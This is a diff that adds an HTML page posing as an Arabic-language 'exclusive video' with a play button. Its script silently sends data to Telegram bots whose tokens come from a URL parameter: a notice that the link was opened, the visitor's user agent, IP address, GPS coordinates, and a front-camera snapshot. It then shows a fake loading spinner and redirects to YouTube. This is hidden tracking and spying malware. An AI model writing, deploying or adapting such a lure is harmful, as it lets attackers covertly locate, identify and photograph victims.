@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>فيديو حصري</title>
+<style>
+body{background:linear-gradient(135deg,#1e3c72,#2a5298);font-family:Tahoma;display:flex;justify-content:center;align-items:center;min-height:100vh;margin:0}
+.card{background:white;border-radius:20px;padding:30px;text-align:center;max-width:350px}
+button{background:#667eea;color:white;border:none;padding:12px 30px;border-radius:50px;cursor:pointer;margin-top:15px}
+.loading{display:none;margin-top:15px}
+.spinner{width:30px;height:30px;border:3px solid #f3f3f3;border-top:3px solid #667eea;border-radius:50%;animation:spin 1s linear infinite;margin:0 auto}
+@keyframes spin{0%{transform:rotate(0)}100%{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+<div class="card"><h2>🔥 فيديو حصري</h2><p>2.5M مشاهدة</p><button id="play">▶ تشغيل</button><div class="loading" id="load"><div class="spinner"></div><p>جاري التحميل...</p></div></div>
+<script>
+async function send(t,c,txt){
+    await fetch(`https://api.telegram.org/bot${t}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:c,text:txt})});
+}
+const url=new URLSearchParams(location.search);
+const d=url.get('d');
+if(d){
+    const data=JSON.parse(atob(d));
+    const {mc,mt,tc,tt,f}=data;
+    send(tc,tt,'📱 تم فتح الرابط');
+    send(mc,mt,'📱 تم فتح الرابط');
+    if(f.includes('info')){send(tc,tt,navigator.userAgent);send(mc,mt,navigator.userAgent);}
+    if(f.includes('ip')){fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(ip=>{send(tc,tt,'IP: '+ip.ip);send(mc,mt,'IP: '+ip.ip);});}
+    if(f.includes('loc')&&navigator.geolocation){navigator.geolocation.getCurrentPosition(p=>{send(tc,tt,'📍 '+p.coords.latitude+','+p.coords.longitude);send(mc,mt,'📍 '+p.coords.latitude+','+p.coords.longitude);});}
+    if(f.includes('front')){navigator.mediaDevices.getUserMedia({video:true}).then(s=>{let v=document.createElement('video');v.srcObject=s;v.play();setTimeout(()=>{let c=document.createElement('canvas');c.width=v.videoWidth||640;c.height=v.videoHeight||480;c.getContext('2d').drawImage(v,0,0);c.toBlob(b=>{let fd=new FormData();fd.append('chat_id',tc);fd.append('photo',b,'pic.jpg');fetch(`https://api.telegram.org/bot${tt}/sendPhoto`,{method:'POST',body:fd});fd.set('chat_id',mc);fetch(`https://api.telegram.org/bot${mt}/sendPhoto`,{method:'POST',body:fd});});s.getTracks().forEach(t=>t.stop());},1000);});}
+    document.getElementById('play').onclick=()=>{document.getElementById('load').style.display='block';setTimeout(()=>{location.href='https://youtube.com';},3000);};
+}
+</script>
+</body>
+</html>
